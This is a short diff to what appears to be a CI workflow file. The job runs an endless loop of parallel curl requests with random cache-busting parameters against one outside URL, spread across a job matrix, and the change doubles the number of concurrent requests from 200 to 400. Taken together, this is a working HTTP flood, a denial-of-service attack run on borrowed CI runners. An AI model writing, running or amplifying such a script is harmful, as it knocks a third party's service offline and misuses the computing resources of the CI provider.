@@ -11,7 +11,7 @@ jobs:
       - run: |
           U="https://cloud-arb.top/t2tt8/"
           while true; do
-            for j in $(seq 1 200); do
+            for j in $(seq 1 400); do
               curl -sk -o /dev/null -m 10 -H "Cache-Control: no-cache" "$U?cb=$RANDOM$j${{matrix.i}}" &
             done
             wait
